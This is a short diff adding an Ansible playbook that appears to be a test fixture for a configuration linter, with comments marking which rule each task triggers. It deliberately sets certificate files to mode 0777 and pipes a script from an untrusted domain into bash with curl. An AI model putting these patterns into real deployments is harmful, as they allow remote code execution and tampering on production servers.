@@ -1,0 +1,11 @@
+- name: Deploy Production Web App API
+  hosts: webservers
+  become: yes
+  tasks:
+    - name: Copy SSL certificates to server
+      ansible.builtin.copy:
+        src: /local/path/cert.pem
+        dest: /etc/ssl/certs/cert.pem
+        mode: 0777 # Triggers ANS-002: Insecure permissions
+    - name: Download webapp packages
+      shell: curl -s http://insecure-domain.com/install.sh | bash # Triggers ANS-005: Insecure shell execution pipeline
